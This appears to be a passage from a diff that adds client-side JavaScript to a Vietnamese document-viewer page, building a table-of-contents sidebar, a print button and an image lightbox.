+                var li = document.createElement('li');
+                li.className = 'rsfv-toc-' + h.tagName.toLowerCase();
+                var a = document.createElement('a');
+                a.href = '#' + h.id;
+                var spanTxt = document.createElement('span');
+                spanTxt.className = 'rsfv-toc-text';
+                spanTxt.textContent = h.textContent.trim();
+                a.appendChild(spanTxt);
+                var pgSec = h.closest('.pdf-page');
+                if (pgSec) {
+                    var pNum = pgSec.getAttribute('data-page') || (pgSec.id || '').replace('pdf-page-', '');
+                    if (pNum) {
+                        var spanPg = document.createElement('span');
+                        spanPg.className = 'rsfv-toc-pg';
+                        spanPg.textContent = 'tr.' + pNum;
+                        a.appendChild(spanPg);
+                    }
+                }
+                a.addEventListener('click', function () {
+                    if (window.innerWidth < 1160) setSidebarOpen(false, false);
+                });
+                li.appendChild(a);
+                tocList.appendChild(li);
+                tocTargets.push(h);
+                tocLinks.push(a);
+            });
+        } else if (isLayout) {
+            Array.prototype.slice.call(document.querySelectorAll('.pdf-page')).forEach(function (sec, i) {
+                if (!sec.id) sec.id = 'pdf-page-' + (i + 1);
+                var pNum = sec.getAttribute('data-page') || String(i + 1);
+                var li = document.createElement('li');
+                li.className = 'rsfv-toc-h2';
+                var a = document.createElement('a');
+                a.href = '#' + sec.id;
+                a.textContent = 'Trang ' + pNum;
+                a.addEventListener('click', function () {
+                    if (window.innerWidth < 1160) setSidebarOpen(false, false);
+                });
+                li.appendChild(a);
+                tocList.appendChild(li);
+                tocTargets.push(sec);
+                tocLinks.push(a);
+            });
+        }
+
+        var defaultOpen = window.innerWidth >= 1160;
+        try {
+            var savedSb = localStorage.getItem(SIDEBAR_KEY);
+            if (window.innerWidth >= 1160 && (savedSb === '0' || savedSb === '1')) defaultOpen = (savedSb === '1');
+        } catch (e) {}
+        setSidebarOpen(defaultOpen, false);
+
+        if (toggleBtn) toggleBtn.addEventListener('click', function () { setSidebarOpen(!document.body.classList.contains('rsfv-sidebar-open'), true); });
+        if (closeBtn) closeBtn.addEventListener('click', function () { setSidebarOpen(false, true); });
+        if (backdrop) backdrop.addEventListener('click', function () { setSidebarOpen(false, false); });
+
+        var activeIdx = -1;
+        function updateActiveToc() {
+            if (!tocTargets.length) return;
+            var best = 0;
+            for (var i = 0; i < tocTargets.length; i++) {
+                if (tocTargets[i].getBoundingClientRect().top <= 120) best = i;
+                else break;
+            }
+            if (best !== activeIdx) {
+                if (activeIdx >= 0 && tocLinks[activeIdx]) tocLinks[activeIdx].classList.remove('active');
+                activeIdx = best;
+                if (tocLinks[activeIdx]) {
+                    tocLinks[activeIdx].classList.add('active');
+                    if (document.body.classList.contains('rsfv-sidebar-open') && tocLinks[activeIdx].scrollIntoView) {
+                        tocLinks[activeIdx].scrollIntoView({ block: 'nearest' });
+                    }
+                }
+            }
+        }
+        var scrollTimer = null;
+        window.addEventListener('scroll', function () {
+            if (scrollTimer) return;
+            scrollTimer = setTimeout(function () { scrollTimer = null; updateActiveToc(); }, 80);
+        }, { passive: true });
+        updateActiveToc();
+    }
+
+    /* Print Button */
+    var printBtn = document.getElementById('rsfv-print-btn');
+    if (printBtn) { printBtn.addEventListener('click', function () { window.print(); }); }
+
+    /* Image Lightbox (click any content image to zoom full resolution) */
+    var lb = document.getElementById('rsfv-img-lightbox'), lbImg = lb.querySelector('img'), lbCap = lb.querySelector('.rsfv-lightbox-cap');
+    function closeLightbox() {
+        lb.classList.remove('open');
+        lb.setAttribute('aria-hidden', 'true');
+        lbImg.removeAttribute('src');
+    }
+    document.querySelectorAll('figure img, .pdf-page img, article img').forEach(function (img) {
+        if (img.closest('#rsfv-img-lightbox')) return;
+        img.title = 'Nhấp để phóng to ảnh gốc';
+        img.addEventListener('click', function () {
+            lbImg.src = img.src; lbImg.alt = img.alt || '';
+            var fig = img.closest('figure');
+            var fc = fig && fig.querySelector('figcaption');
+            lbCap.textContent = fc ? fc.textContent.trim() : (img.alt || '');
+            lb.classList.add('open');
+            lb.setAttribute('aria-hidden', 'false');
+        });
+    });
+    lb.addEventListener('click', closeLightbox);
+    document.addEventListener('keydown', function (e) { if (e.key === 'Escape') closeLightbox(); });
+})();
+</script>
+</body>
+</html>
